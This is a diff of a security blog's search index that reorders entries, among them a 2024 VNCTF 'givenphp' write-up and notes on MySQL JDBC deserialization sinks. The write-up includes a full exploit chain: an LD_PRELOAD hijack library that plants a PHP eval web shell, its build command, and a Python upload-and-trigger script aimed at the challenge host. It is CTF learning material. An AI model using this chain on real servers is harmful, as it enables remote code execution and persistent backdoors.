@@ -1,50 +1,6 @@
 <?xml version="1.0" encoding="utf-8"?>
 <search>
   <entry>
-    <title>2024 vnctf givenphp</title>
-    <url>/2024/03/08/2024-vnctf-givenphp/</url>
-    <content><![CDATA[<h1 id="2024-vnctf-givenphp"><a href="#2024-vnctf-givenphp" class="headerlink" title="2024 vnctf givenphp"></a>2024 vnctf givenphp</h1><h2 id="前置知识"><a href="#前置知识" class="headerlink" title="前置知识"></a>前置知识</h2><p>LD_LIBRARY_PATH </p>
-<p>是一个linux的环境变量，当执行一个程序时，如果此程序依赖于动态链接的共享库，也就是.so文件，会先在查找LD_LIBRARY_PATH环境变量指定的目录然后是默认共享库（&#x2F;lib ,&#x2F;user&#x2F;lib）</p>
-<p> LD_PRELOAD</p>
-<p>在 <code>LD_PRELOAD</code> 中指定的文件会在动态链接器按照固定规则搜索共享库之前装载，他比 <code>LD_LIBRARY_PATH</code> 所指定的目录中的共享库还要优先 </p>
-<p>共享库（如：动态库）搜索顺序如下：</p>
-<ol>
-<li><p>LD_PRELOAD 环境变量指定的共享库路径；</p>
-</li>
-<li><p>LD_LIBRARY_PATH 环境变量指定的共享库路径；</p>
-</li>
-<li><p>-rpath 链接时指定的共享库路径；</p>
-</li>
-<li><p>&#x2F;etc&#x2F;ld.so.conf 配置文件指定的共享库路径；</p>
-</li>
-<li><p>默认共享库路径，&#x2F;usr&#x2F;lib，lib</p>
-<h2 id="题目"><a href="#题目" class="headerlink" title="题目"></a>题目</h2></li>
-</ol>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="title function_ invoke__">highlight_file</span>(<span class="keyword">__FILE__</span>);</span><br><span class="line"><span class="keyword">if</span>(<span class="keyword">isset</span>(<span class="variable">$_POST</span>[<span class="string">&#x27;upload&#x27;</span>]))&#123;</span><br><span class="line">    <span class="title function_ invoke__">handleFileUpload</span>(<span class="variable">$_FILES</span>[<span class="string">&#x27;file&#x27;</span>]);</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span>(<span class="keyword">isset</span>(<span class="variable">$_GET</span>[<span class="string">&#x27;challenge&#x27;</span>]))&#123;</span><br><span class="line">    <span class="title function_ invoke__">waf</span>();</span><br><span class="line">    <span class="variable">$value</span>=<span class="variable">$_GET</span>[<span class="string">&#x27;value&#x27;</span>];</span><br><span class="line">    <span class="variable">$key</span>=<span class="variable">$_GET</span>[<span class="string">&#x27;key&#x27;</span>];</span><br><span class="line">    <span class="variable">$func</span>=<span class="title function_ invoke__">create_function</span>(<span class="string">&quot;&quot;</span>,<span class="string">&quot;putenv(&#x27;<span class="subst">$key</span>=<span class="subst">$value</span>&#x27;);&quot;</span>);</span><br><span class="line">    <span class="keyword">if</span>(<span class="variable">$func</span>==<span class="variable">$_GET</span>[<span class="string">&#x27;guess&#x27;</span>])&#123;</span><br><span class="line">        <span class="variable">$func</span>();</span><br><span class="line">        <span class="title function_ invoke__">system</span>(<span class="string">&quot;whoami&quot;</span>);</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"><span class="function"><span class="keyword">function</span> <span class="title">waf</span>(<span class="params"></span>)</span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">    <span class="keyword">if</span>(<span class="title function_ invoke__">preg_match</span>(<span class="string">&#x27;/\&#x27;|&quot;|%|\(|\)|;|bash/i&#x27;</span>,<span class="variable">$_GET</span>[<span class="string">&#x27;key&#x27;</span>])||<span class="title function_ invoke__">preg_match</span>(<span class="string">&#x27;/\&#x27;|&quot;|%|\(|\)|;|bash/i&#x27;</span>,<span class="variable">$_GET</span>[<span class="string">&#x27;value&#x27;</span>]))&#123;</span><br><span class="line">        <span class="keyword">die</span>(<span class="string">&quot;evil input!!!&quot;</span>);</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"><span class="function"><span class="keyword">function</span> <span class="title">handleFileUpload</span>(<span class="params"><span class="variable">$file</span></span>)</span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">    <span class="variable">$uploadDirectory</span> = <span class="string">&#x27;/tmp/&#x27;</span>;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">if</span> (<span class="variable">$file</span>[<span class="string">&#x27;error&#x27;</span>] !== UPLOAD_ERR_OK) &#123;</span><br><span class="line">        <span class="keyword">echo</span> <span class="string">&#x27;文件上传失败。&#x27;</span>;</span><br><span class="line">        <span class="keyword">return</span>;</span><br><span class="line">    &#125;</span><br><span class="line">    <span class="variable">$fileExtension</span> = <span class="title function_ invoke__">pathinfo</span>(<span class="variable">$file</span>[<span class="string">&#x27;name&#x27;</span>], PATHINFO_EXTENSION);</span><br><span class="line"></span><br><span class="line">    <span class="variable">$newFileName</span> = <span class="title function_ invoke__">uniqid</span>(<span class="string">&#x27;uploaded_file_&#x27;</span>, <span class="literal">true</span>) . <span class="string">&#x27;.&#x27;</span> . <span class="variable">$fileExtension</span>;</span><br><span class="line">    <span class="variable">$destination</span> = <span class="variable">$uploadDirectory</span> . <span class="variable">$newFileName</span>;</span><br><span class="line">    <span class="keyword">if</span> (<span class="title function_ invoke__">move_uploaded_file</span>(<span class="variable">$file</span>[<span class="string">&#x27;tmp_name&#x27;</span>], <span class="variable">$destination</span>)) &#123;</span><br><span class="line">        <span class="keyword">echo</span> <span class="variable">$destination</span>;</span><br><span class="line">    &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">        <span class="keyword">echo</span> <span class="string">&#x27;文件移动失败。&#x27;</span>;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-
-<p> 题目有两个功能，一个是文件上传到&#x2F;tmp目录下，还有一个是环境变量修改</p>
-<p>根据本地测试，无论key和value是什么，$fun都是 <font color='red'>\x00lambda_1</font></p>
-<p><img src="https://img2.imgtp.com/2024/03/08/GlWohA07.png"></p>
-<p> 然后是LD劫持 </p>
-<p>1.c，把木马写到www目录下</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="meta">#<span class="keyword">include</span> <span class="string">&lt;stdio.h&gt;</span></span></span><br><span class="line"><span class="meta">#<span class="keyword">include</span> <span class="string">&lt;stdlib.h&gt;</span></span></span><br><span class="line"></span><br><span class="line"><span class="type">int</span> <span class="title function_">puts</span><span class="params">(<span class="type">const</span> <span class="type">char</span> *message)</span> &#123;</span><br><span class="line">  <span class="built_in">printf</span>(<span class="string">&quot;ok&quot;</span>);</span><br><span class="line">  system(<span class="string">&quot;echo &#x27;&lt;?php @eval($_POST[1]);?&gt;&#x27; &gt; /var/www/html/shell.php&quot;</span>);</span><br><span class="line">  <span class="keyword">return</span> <span class="number">0</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-
-<p>kail执行命令生成1.so文件</p>
-<figure class="highlight shell"><table><tr><td class="code"><pre><span class="line">gcc -fPIC -shared -o 1.so 1.c -nostartfiles</span><br></pre></td></tr></table></figure>
-
-<p>python 发上传包</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> requests</span><br><span class="line">url = <span class="string">&#x27;http://6179e5b0-1ddf-43cc-8135-8796de783f38.vnctf2024.manqiu.top/&#x27;</span></span><br><span class="line"></span><br><span class="line">data = &#123;</span><br><span class="line">    <span class="string">&quot;upload&quot;</span>:<span class="number">1</span></span><br><span class="line">&#125;</span><br><span class="line">file = &#123;</span><br><span class="line">    <span class="string">&quot;file&quot;</span>:<span class="built_in">open</span>(<span class="string">&#x27;1.so&#x27;</span>,<span class="string">&#x27;rb&#x27;</span>)</span><br><span class="line">&#125;</span><br><span class="line">r = requests.post(url,data=data,files=file)</span><br><span class="line"><span class="comment"># print(r.text)</span></span><br><span class="line"></span><br><span class="line">value = r.text[-<span class="number">45</span>:]</span><br><span class="line"></span><br><span class="line">param = &#123;</span><br><span class="line">    <span class="string">&quot;challenge&quot;</span>:<span class="number">1</span>,</span><br><span class="line">    <span class="string">&quot;key&quot;</span>:<span class="string">&quot;LD_PRELOAD&quot;</span>,</span><br><span class="line">    <span class="string">&quot;value&quot;</span>:value,</span><br><span class="line">    <span class="string">&quot;guess&quot;</span>:<span class="string">&#x27;\x00lambda_1&#x27;</span></span><br><span class="line">&#125;</span><br><span class="line">r = requests.get(url,params=param)</span><br><span class="line"><span class="built_in">print</span>(r.text)</span><br></pre></td></tr></table></figure>
-
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404240043139.png"></p>
-]]></content>
-      <categories>
-        <category>网络安全</category>
-      </categories>
-      <tags>
-        <tag>LD_LIBRARY劫持</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>fastjson反序列化</title>
     <url>/2024/04/22/1fastjson%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/</url>
     <content><![CDATA[<h1 id="fastjson反序列化"><a href="#fastjson反序列化" class="headerlink" title="fastjson反序列化"></a>fastjson<a href="https://xz.aliyun.com/t/12096?time__1311=mqmhBKDvq+oTDsD7GjICDAxQqAKG=Q1Qb4D&alichlgref=https://account.aliyun.com/">反序列化</a></h1><p>fastjson最经典的部分是自动触发getter来getProperties加载字节码，如何触发getter可以通过JSON.parse触发，也可以通过toJSONString触发，很有意思的是JSON这个类的tostring就是toJSONString </p>
@@ -93,6 +49,77 @@
       </categories>
       <tags>
         <tag>fastjson反序列化</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>2024 vnctf givenphp</title>
+    <url>/2024/03/08/2024-vnctf-givenphp/</url>
+    <content><![CDATA[<h1 id="2024-vnctf-givenphp"><a href="#2024-vnctf-givenphp" class="headerlink" title="2024 vnctf givenphp"></a>2024 vnctf givenphp</h1><h2 id="前置知识"><a href="#前置知识" class="headerlink" title="前置知识"></a>前置知识</h2><p>LD_LIBRARY_PATH </p>
+<p>是一个linux的环境变量，当执行一个程序时，如果此程序依赖于动态链接的共享库，也就是.so文件，会先在查找LD_LIBRARY_PATH环境变量指定的目录然后是默认共享库（&#x2F;lib ,&#x2F;user&#x2F;lib）</p>
+<p> LD_PRELOAD</p>
+<p>在 <code>LD_PRELOAD</code> 中指定的文件会在动态链接器按照固定规则搜索共享库之前装载，他比 <code>LD_LIBRARY_PATH</code> 所指定的目录中的共享库还要优先 </p>
+<p>共享库（如：动态库）搜索顺序如下：</p>
+<ol>
+<li><p>LD_PRELOAD 环境变量指定的共享库路径；</p>
+</li>
+<li><p>LD_LIBRARY_PATH 环境变量指定的共享库路径；</p>
+</li>
+<li><p>-rpath 链接时指定的共享库路径；</p>
+</li>
+<li><p>&#x2F;etc&#x2F;ld.so.conf 配置文件指定的共享库路径；</p>
+</li>
+<li><p>默认共享库路径，&#x2F;usr&#x2F;lib，lib</p>
+<h2 id="题目"><a href="#题目" class="headerlink" title="题目"></a>题目</h2></li>
+</ol>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="title function_ invoke__">highlight_file</span>(<span class="keyword">__FILE__</span>);</span><br><span class="line"><span class="keyword">if</span>(<span class="keyword">isset</span>(<span class="variable">$_POST</span>[<span class="string">&#x27;upload&#x27;</span>]))&#123;</span><br><span class="line">    <span class="title function_ invoke__">handleFileUpload</span>(<span class="variable">$_FILES</span>[<span class="string">&#x27;file&#x27;</span>]);</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span>(<span class="keyword">isset</span>(<span class="variable">$_GET</span>[<span class="string">&#x27;challenge&#x27;</span>]))&#123;</span><br><span class="line">    <span class="title function_ invoke__">waf</span>();</span><br><span class="line">    <span class="variable">$value</span>=<span class="variable">$_GET</span>[<span class="string">&#x27;value&#x27;</span>];</span><br><span class="line">    <span class="variable">$key</span>=<span class="variable">$_GET</span>[<span class="string">&#x27;key&#x27;</span>];</span><br><span class="line">    <span class="variable">$func</span>=<span class="title function_ invoke__">create_function</span>(<span class="string">&quot;&quot;</span>,<span class="string">&quot;putenv(&#x27;<span class="subst">$key</span>=<span class="subst">$value</span>&#x27;);&quot;</span>);</span><br><span class="line">    <span class="keyword">if</span>(<span class="variable">$func</span>==<span class="variable">$_GET</span>[<span class="string">&#x27;guess&#x27;</span>])&#123;</span><br><span class="line">        <span class="variable">$func</span>();</span><br><span class="line">        <span class="title function_ invoke__">system</span>(<span class="string">&quot;whoami&quot;</span>);</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"><span class="function"><span class="keyword">function</span> <span class="title">waf</span>(<span class="params"></span>)</span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">    <span class="keyword">if</span>(<span class="title function_ invoke__">preg_match</span>(<span class="string">&#x27;/\&#x27;|&quot;|%|\(|\)|;|bash/i&#x27;</span>,<span class="variable">$_GET</span>[<span class="string">&#x27;key&#x27;</span>])||<span class="title function_ invoke__">preg_match</span>(<span class="string">&#x27;/\&#x27;|&quot;|%|\(|\)|;|bash/i&#x27;</span>,<span class="variable">$_GET</span>[<span class="string">&#x27;value&#x27;</span>]))&#123;</span><br><span class="line">        <span class="keyword">die</span>(<span class="string">&quot;evil input!!!&quot;</span>);</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"><span class="function"><span class="keyword">function</span> <span class="title">handleFileUpload</span>(<span class="params"><span class="variable">$file</span></span>)</span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">    <span class="variable">$uploadDirectory</span> = <span class="string">&#x27;/tmp/&#x27;</span>;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">if</span> (<span class="variable">$file</span>[<span class="string">&#x27;error&#x27;</span>] !== UPLOAD_ERR_OK) &#123;</span><br><span class="line">        <span class="keyword">echo</span> <span class="string">&#x27;文件上传失败。&#x27;</span>;</span><br><span class="line">        <span class="keyword">return</span>;</span><br><span class="line">    &#125;</span><br><span class="line">    <span class="variable">$fileExtension</span> = <span class="title function_ invoke__">pathinfo</span>(<span class="variable">$file</span>[<span class="string">&#x27;name&#x27;</span>], PATHINFO_EXTENSION);</span><br><span class="line"></span><br><span class="line">    <span class="variable">$newFileName</span> = <span class="title function_ invoke__">uniqid</span>(<span class="string">&#x27;uploaded_file_&#x27;</span>, <span class="literal">true</span>) . <span class="string">&#x27;.&#x27;</span> . <span class="variable">$fileExtension</span>;</span><br><span class="line">    <span class="variable">$destination</span> = <span class="variable">$uploadDirectory</span> . <span class="variable">$newFileName</span>;</span><br><span class="line">    <span class="keyword">if</span> (<span class="title function_ invoke__">move_uploaded_file</span>(<span class="variable">$file</span>[<span class="string">&#x27;tmp_name&#x27;</span>], <span class="variable">$destination</span>)) &#123;</span><br><span class="line">        <span class="keyword">echo</span> <span class="variable">$destination</span>;</span><br><span class="line">    &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">        <span class="keyword">echo</span> <span class="string">&#x27;文件移动失败。&#x27;</span>;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p> 题目有两个功能，一个是文件上传到&#x2F;tmp目录下，还有一个是环境变量修改</p>
+<p>根据本地测试，无论key和value是什么，$fun都是 <font color='red'>\x00lambda_1</font></p>
+<p><img src="https://img2.imgtp.com/2024/03/08/GlWohA07.png"></p>
+<p> 然后是LD劫持 </p>
+<p>1.c，把木马写到www目录下</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="meta">#<span class="keyword">include</span> <span class="string">&lt;stdio.h&gt;</span></span></span><br><span class="line"><span class="meta">#<span class="keyword">include</span> <span class="string">&lt;stdlib.h&gt;</span></span></span><br><span class="line"></span><br><span class="line"><span class="type">int</span> <span class="title function_">puts</span><span class="params">(<span class="type">const</span> <span class="type">char</span> *message)</span> &#123;</span><br><span class="line">  <span class="built_in">printf</span>(<span class="string">&quot;ok&quot;</span>);</span><br><span class="line">  system(<span class="string">&quot;echo &#x27;&lt;?php @eval($_POST[1]);?&gt;&#x27; &gt; /var/www/html/shell.php&quot;</span>);</span><br><span class="line">  <span class="keyword">return</span> <span class="number">0</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>kail执行命令生成1.so文件</p>
+<figure class="highlight shell"><table><tr><td class="code"><pre><span class="line">gcc -fPIC -shared -o 1.so 1.c -nostartfiles</span><br></pre></td></tr></table></figure>
+
+<p>python 发上传包</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> requests</span><br><span class="line">url = <span class="string">&#x27;http://6179e5b0-1ddf-43cc-8135-8796de783f38.vnctf2024.manqiu.top/&#x27;</span></span><br><span class="line"></span><br><span class="line">data = &#123;</span><br><span class="line">    <span class="string">&quot;upload&quot;</span>:<span class="number">1</span></span><br><span class="line">&#125;</span><br><span class="line">file = &#123;</span><br><span class="line">    <span class="string">&quot;file&quot;</span>:<span class="built_in">open</span>(<span class="string">&#x27;1.so&#x27;</span>,<span class="string">&#x27;rb&#x27;</span>)</span><br><span class="line">&#125;</span><br><span class="line">r = requests.post(url,data=data,files=file)</span><br><span class="line"><span class="comment"># print(r.text)</span></span><br><span class="line"></span><br><span class="line">value = r.text[-<span class="number">45</span>:]</span><br><span class="line"></span><br><span class="line">param = &#123;</span><br><span class="line">    <span class="string">&quot;challenge&quot;</span>:<span class="number">1</span>,</span><br><span class="line">    <span class="string">&quot;key&quot;</span>:<span class="string">&quot;LD_PRELOAD&quot;</span>,</span><br><span class="line">    <span class="string">&quot;value&quot;</span>:value,</span><br><span class="line">    <span class="string">&quot;guess&quot;</span>:<span class="string">&#x27;\x00lambda_1&#x27;</span></span><br><span class="line">&#125;</span><br><span class="line">r = requests.get(url,params=param)</span><br><span class="line"><span class="built_in">print</span>(r.text)</span><br></pre></td></tr></table></figure>
+
+<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404240043139.png"></p>
+]]></content>
+      <categories>
+        <category>网络安全</category>
+      </categories>
+      <tags>
+        <tag>LD_LIBRARY劫持</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>jdbc反序列化</title>
+    <url>/2024/04/22/3jdbc%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/</url>
+    <content><![CDATA[<h1 id="jdbc反序列化"><a href="#jdbc反序列化" class="headerlink" title="jdbc反序列化"></a>jdbc反序列化</h1><p>使用环境</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">&lt;dependency&gt;</span><br><span class="line">        &lt;groupId&gt;mysql&lt;/groupId&gt;</span><br><span class="line">        &lt;artifactId&gt;mysql-connector-java&lt;/artifactId&gt;</span><br><span class="line">        &lt;version&gt;8.0.12&lt;/version&gt;</span><br><span class="line">    &lt;/dependency&gt;</span><br></pre></td></tr></table></figure>
+
+<p>如下是简单使用，主要是利用<font color='red'>DriverManager.getConnection</font>进行连接</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="keyword">package</span> com.example.jdbc;</span><br><span class="line"></span><br><span class="line"><span class="keyword">import</span> java.sql.*;</span><br><span class="line"></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">demo</span> &#123;</span><br><span class="line">    <span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">void</span> <span class="title function_">main</span><span class="params">(String[] args)</span> <span class="keyword">throws</span> ClassNotFoundException, SQLException &#123;</span><br><span class="line">        <span class="type">String</span> <span class="variable">Driver</span> <span class="operator">=</span> <span class="string">&quot;com.mysql.cj.jdbc.Driver&quot;</span>; <span class="comment">//从 mysql-connector-java 6开始</span></span><br><span class="line"><span class="comment">//String Driver = &quot;com.mysql.jdbc.Driver&quot;; // mysql-connector-java 5</span></span><br><span class="line">        String DB_URL=<span class="string">&quot;jdbc:mysql://127.0.0.1:3306/db_1?serverTimezone=UTC&quot;</span>;</span><br><span class="line"><span class="comment">//1.加载启动</span></span><br><span class="line">        Class.forName(Driver);</span><br><span class="line"><span class="comment">//2.建立连接</span></span><br><span class="line">        <span class="type">Connection</span> <span class="variable">conn</span> <span class="operator">=</span> DriverManager.getConnection(DB_URL,<span class="string">&quot;root&quot;</span>,<span class="string">&quot;1111&quot;</span>);</span><br><span class="line"><span class="comment">//3.操作数据库，实现增删改查</span></span><br><span class="line">        <span class="type">Statement</span> <span class="variable">stmt</span> <span class="operator">=</span> conn.createStatement();</span><br><span class="line">        <span class="type">ResultSet</span> <span class="variable">rs</span> <span class="operator">=</span> stmt.executeQuery(<span class="string">&quot;select * from users&quot;</span>);</span><br><span class="line"><span class="comment">//如果有数据，rs.next()返回true</span></span><br><span class="line">        <span class="keyword">while</span>(rs.next())&#123;</span><br><span class="line">            System.out.println(rs.getString(<span class="string">&quot;id&quot;</span>)+<span class="string">&quot; : &quot;</span>+rs.getString(<span class="string">&quot;name&quot;</span>));</span><br><span class="line">    &#125;</span><br><span class="line">&#125;&#125;</span><br></pre></td></tr></table></figure>
+
+<p>主要是resultsetimpl.getobject有反序列化漏洞</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404240031205.png"></p>
+<p>接下来是找谁调用了getobject,找到了<font color='red'>com.mysql.cj.jdbc.interceptors.populateMapWithSessionStatusValues</font>方法</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="keyword">private</span> <span class="keyword">void</span> <span class="title function_">populateMapWithSessionStatusValues</span><span class="params">(Map&lt;String, String&gt; toPopulate)</span> &#123;</span><br><span class="line">    <span class="type">Statement</span> <span class="variable">stmt</span> <span class="operator">=</span> <span class="literal">null</span>;</span><br><span class="line">    <span class="type">ResultSet</span> <span class="variable">rs</span> <span class="operator">=</span> <span class="literal">null</span>;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">try</span> &#123;</span><br><span class="line">        <span class="keyword">try</span> &#123;</span><br><span class="line">            toPopulate.clear();</span><br><span class="line">            stmt = <span class="built_in">this</span>.connection.createStatement();</span><br><span class="line">            rs = stmt.executeQuery(<span class="string">&quot;SHOW SESSION STATUS&quot;</span>);</span><br><span class="line">            ResultSetUtil.resultSetToMap(toPopulate, rs);</span><br><span class="line">        &#125; <span class="keyword">finally</span> &#123;</span><br><span class="line">            <span class="keyword">if</span> (rs != <span class="literal">null</span>) &#123;</span><br><span class="line">                rs.close();</span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">            <span class="keyword">if</span> (stmt != <span class="literal">null</span>) &#123;</span><br><span class="line">                stmt.close();</span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">        &#125;</span><br><span class="line"></span><br><span class="line">    &#125; <span class="keyword">catch</span> (SQLException var8) &#123;</span><br><span class="line">        <span class="keyword">throw</span> ExceptionFactory.createException(var8.getMessage(), var8);</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>他会自动进行查询<font color='red'>SHOW SESSION STATUS</font>并返回结果调用 <font color='red'>ResultSetUtil.resultSetToMap</font></p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">void</span> <span class="title function_">resultSetToMap</span><span class="params">(Map mappedValues, ResultSet rs)</span> <span class="keyword">throws</span> SQLException &#123;</span><br><span class="line">      <span class="keyword">while</span>(rs.next()) &#123;</span><br><span class="line">          mappedValues.put(rs.getObject(<span class="number">1</span>), rs.getObject(<span class="number">2</span>));</span><br><span class="line">      &#125;</span><br><span class="line"></span><br><span class="line">  &#125;</span><br></pre></td></tr></table></figure>
+
+<p>resultSetToMap就调用了getObject方法</p>
+<p> 此处columnIndex为2处才能走到反序列化的代码逻辑，为1则直接返回null </p>
+]]></content>
+      <categories>
+        <category>网络安全</category>
+      </categories>
+      <tags>
+        <tag>jdbc反序列化</tag>
       </tags>
   </entry>
   <entry>
@@ -160,33 +187,6 @@
       </tags>
   </entry>
   <entry>
-    <title>jdbc反序列化</title>
-    <url>/2024/04/22/3jdbc%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/</url>
-    <content><![CDATA[<h1 id="jdbc反序列化"><a href="#jdbc反序列化" class="headerlink" title="jdbc反序列化"></a>jdbc反序列化</h1><p>使用环境</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">&lt;dependency&gt;</span><br><span class="line">        &lt;groupId&gt;mysql&lt;/groupId&gt;</span><br><span class="line">        &lt;artifactId&gt;mysql-connector-java&lt;/artifactId&gt;</span><br><span class="line">        &lt;version&gt;8.0.12&lt;/version&gt;</span><br><span class="line">    &lt;/dependency&gt;</span><br></pre></td></tr></table></figure>
-
-<p>如下是简单使用，主要是利用<font color='red'>DriverManager.getConnection</font>进行连接</p>
-<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="keyword">package</span> com.example.jdbc;</span><br><span class="line"></span><br><span class="line"><span class="keyword">import</span> java.sql.*;</span><br><span class="line"></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">demo</span> &#123;</span><br><span class="line">    <span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">void</span> <span class="title function_">main</span><span class="params">(String[] args)</span> <span class="keyword">throws</span> ClassNotFoundException, SQLException &#123;</span><br><span class="line">        <span class="type">String</span> <span class="variable">Driver</span> <span class="operator">=</span> <span class="string">&quot;com.mysql.cj.jdbc.Driver&quot;</span>; <span class="comment">//从 mysql-connector-java 6开始</span></span><br><span class="line"><span class="comment">//String Driver = &quot;com.mysql.jdbc.Driver&quot;; // mysql-connector-java 5</span></span><br><span class="line">        String DB_URL=<span class="string">&quot;jdbc:mysql://127.0.0.1:3306/db_1?serverTimezone=UTC&quot;</span>;</span><br><span class="line"><span class="comment">//1.加载启动</span></span><br><span class="line">        Class.forName(Driver);</span><br><span class="line"><span class="comment">//2.建立连接</span></span><br><span class="line">        <span class="type">Connection</span> <span class="variable">conn</span> <span class="operator">=</span> DriverManager.getConnection(DB_URL,<span class="string">&quot;root&quot;</span>,<span class="string">&quot;1111&quot;</span>);</span><br><span class="line"><span class="comment">//3.操作数据库，实现增删改查</span></span><br><span class="line">        <span class="type">Statement</span> <span class="variable">stmt</span> <span class="operator">=</span> conn.createStatement();</span><br><span class="line">        <span class="type">ResultSet</span> <span class="variable">rs</span> <span class="operator">=</span> stmt.executeQuery(<span class="string">&quot;select * from users&quot;</span>);</span><br><span class="line"><span class="comment">//如果有数据，rs.next()返回true</span></span><br><span class="line">        <span class="keyword">while</span>(rs.next())&#123;</span><br><span class="line">            System.out.println(rs.getString(<span class="string">&quot;id&quot;</span>)+<span class="string">&quot; : &quot;</span>+rs.getString(<span class="string">&quot;name&quot;</span>));</span><br><span class="line">    &#125;</span><br><span class="line">&#125;&#125;</span><br></pre></td></tr></table></figure>
-
-<p>主要是resultsetimpl.getobject有反序列化漏洞</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404240031205.png"></p>
-<p>接下来是找谁调用了getobject,找到了<font color='red'>com.mysql.cj.jdbc.interceptors.populateMapWithSessionStatusValues</font>方法</p>
-<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="keyword">private</span> <span class="keyword">void</span> <span class="title function_">populateMapWithSessionStatusValues</span><span class="params">(Map&lt;String, String&gt; toPopulate)</span> &#123;</span><br><span class="line">    <span class="type">Statement</span> <span class="variable">stmt</span> <span class="operator">=</span> <span class="literal">null</span>;</span><br><span class="line">    <span class="type">ResultSet</span> <span class="variable">rs</span> <span class="operator">=</span> <span class="literal">null</span>;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">try</span> &#123;</span><br><span class="line">        <span class="keyword">try</span> &#123;</span><br><span class="line">            toPopulate.clear();</span><br><span class="line">            stmt = <span class="built_in">this</span>.connection.createStatement();</span><br><span class="line">            rs = stmt.executeQuery(<span class="string">&quot;SHOW SESSION STATUS&quot;</span>);</span><br><span class="line">            ResultSetUtil.resultSetToMap(toPopulate, rs);</span><br><span class="line">        &#125; <span class="keyword">finally</span> &#123;</span><br><span class="line">            <span class="keyword">if</span> (rs != <span class="literal">null</span>) &#123;</span><br><span class="line">                rs.close();</span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">            <span class="keyword">if</span> (stmt != <span class="literal">null</span>) &#123;</span><br><span class="line">                stmt.close();</span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">        &#125;</span><br><span class="line"></span><br><span class="line">    &#125; <span class="keyword">catch</span> (SQLException var8) &#123;</span><br><span class="line">        <span class="keyword">throw</span> ExceptionFactory.createException(var8.getMessage(), var8);</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-
-<p>他会自动进行查询<font color='red'>SHOW SESSION STATUS</font>并返回结果调用 <font color='red'>ResultSetUtil.resultSetToMap</font></p>
-<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">void</span> <span class="title function_">resultSetToMap</span><span class="params">(Map mappedValues, ResultSet rs)</span> <span class="keyword">throws</span> SQLException &#123;</span><br><span class="line">      <span class="keyword">while</span>(rs.next()) &#123;</span><br><span class="line">          mappedValues.put(rs.getObject(<span class="number">1</span>), rs.getObject(<span class="number">2</span>));</span><br><span class="line">      &#125;</span><br><span class="line"></span><br><span class="line">  &#125;</span><br></pre></td></tr></table></figure>
-
-<p>resultSetToMap就调用了getObject方法</p>
-<p> 此处columnIndex为2处才能走到反序列化的代码逻辑，为1则直接返回null </p>
-]]></content>
-      <categories>
-        <category>网络安全</category>
-      </categories>
-      <tags>
-        <tag>jdbc反序列化</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>Unsafe</title>
     <url>/2024/03/17/4Unsafe/</url>
